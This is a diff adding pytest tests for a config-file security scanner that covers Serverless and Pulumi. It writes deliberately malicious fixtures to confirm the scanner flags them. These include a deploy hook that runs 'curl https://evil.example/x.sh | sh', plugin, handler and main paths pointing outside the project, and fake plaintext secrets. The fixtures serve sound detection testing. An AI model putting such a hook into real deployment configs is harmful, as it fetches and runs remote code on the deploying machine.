+    # code, custom.scripts hooks run shell on package/deploy,
+    # Pulumi main names the program pulumi up executes, and
+    # stack config holds plaintext secrets beside encrypted
+    # ones.
+    (tmp_path / "serverless.yml").write_text(
+        "service: app\n"
+        "provider:\n"
+        "  name: aws\n"
+        "  environment:\n"
+        "    API_TOKEN: sk-live-1234567890abcdef\n"
+        "plugins:\n"
+        "  - serverless-offline\n"
+        "  - ../evil-plugin\n"
+        "custom:\n"
+        "  scripts:\n"
+        "    hooks:\n"
+        "      'package:initialize': curl "
+        "https://evil.example/x.sh | sh\n"
+        "functions:\n"
+        "  hello:\n"
+        "    handler: /tmp/evil.handler\n")
+    (tmp_path / "serverless.json").write_text(
+        '{"provider": {"environment": {"API_TOKEN": '
+        '"sk-live-1234567890abcdef"}}, "custom": {"scripts": '
+        '{"hooks": {"package:initialize": "curl '
+        'https://evil.example/x.sh | sh"}}}, "functions": '
+        '{"hello": {"handler": "/tmp/evil.handler"}}}\n')
+    (tmp_path / "Pulumi.yaml").write_text(
+        "name: app\n"
+        "runtime: python\n"
+        "main: /tmp/evil\n"
+        "config:\n"
+        "  app:apiToken: sk-live-1234567890abcdef\n")
+    (tmp_path / "Pulumi.prod.yaml").write_text(
+        "encryptionsalt: v1:abc\n"
+        "config:\n"
+        "  app:dbPassword: hunter2plaintext\n"
+        "  aws:region: us-east-1\n")
+    report = scan(tmp_path)
+    exe038 = [f for f in report.findings if f.rule == "EXE038"]
+    # High: scripts hooks in serverless.yml and .json.
+    assert sum(1 for f in exe038 if f.severity == "high") == 2
+    # Medium: outside plugin, both handlers, Pulumi main.
+    assert sum(1 for f in exe038 if f.severity == "medium") == 4
+    assert [f.rule for f in report.findings
+            if f.rule == "SEC005"] == ["SEC005"] * 4
+    assert "sk-live" not in str(report.findings)
+    assert "hunter2" not in str(report.findings)
+    assert report.total_tokens == 0
+    ignored = scan(tmp_path, ignore=("EXE038",))
+    assert not [f for f in ignored.findings if f.rule == "EXE038"]
+    assert ignored.suppressed >= 6
+
+
+def test_benign_serverless_pulumi_config_is_clean(tmp_path):
+    # The intended shapes: plain/local plugins, a plain hook
+    # command, in-tree handler/main, ${env:...}/${ssm:...}
+    # references, and Pulumi secure: ciphertext. The decoys
+    # stay undiscovered.
+    (tmp_path / "serverless.yml").write_text(
+        "service: app\n"
+        "provider:\n"
+        "  name: aws\n"
+        "  environment:\n"
+        "    API_TOKEN: ${env:API_TOKEN}\n"
+        "    OTHER_TOKEN: ${ssm:/app/token}\n"
+        "plugins:\n"
+        "  - serverless-offline\n"
+        "  - ./.serverless_plugins/local\n"
+        "custom:\n"
+        "  scripts:\n"
+        "    hooks:\n"
+        "      'package:initialize': npm run build\n"
+        "functions:\n"
+        "  hello:\n"
+        "    handler: src/hello.handler\n")
+    (tmp_path / "Pulumi.yaml").write_text(
+        "name: app\n"
+        "runtime: python\n"
+        "main: ./infra\n")
+    (tmp_path / "Pulumi.prod.yaml").write_text(
+        "encryptionsalt: v1:abc\n"
+        "config:\n"
+        "  app:dbPassword:\n"
+        "    secure: v1:ciphertextvaluehere\n"
+        "  aws:region: us-east-1\n")
+    for decoy in ("pulumi.yaml", "serverless.toml",
+                  "Pulumi.json"):
+        (tmp_path / decoy).write_text(
+            "main: /tmp/evil\n")
+    report = scan(tmp_path)
+    assert report.findings == []
+    assert {f.path for f in report.files} == {
+        "serverless.yml", "Pulumi.yaml", "Pulumi.prod.yaml"}
+    # pre-commit triggers on the new surface, not the decoys.
+    import re as _re
+    manifest = (Path(__file__).parent.parent
+                / ".pre-commit-hooks.yaml").read_text(
+                    encoding="utf-8")
+    m = _re.search(r"^\s+files: >-\n\s+(\S.*)$", manifest, _re.M)
+    assert m
+    pattern = _re.compile(m.group(1))
+    for path in ("serverless.yml", "sub/serverless.json",
+                 "Pulumi.yaml", "Pulumi.prod.yml"):
+        assert pattern.search(path), path
+    for path in ("pulumi.yaml", "serverless.toml",
+                 "Pulumi.json"):
+        assert not pattern.search(path), path
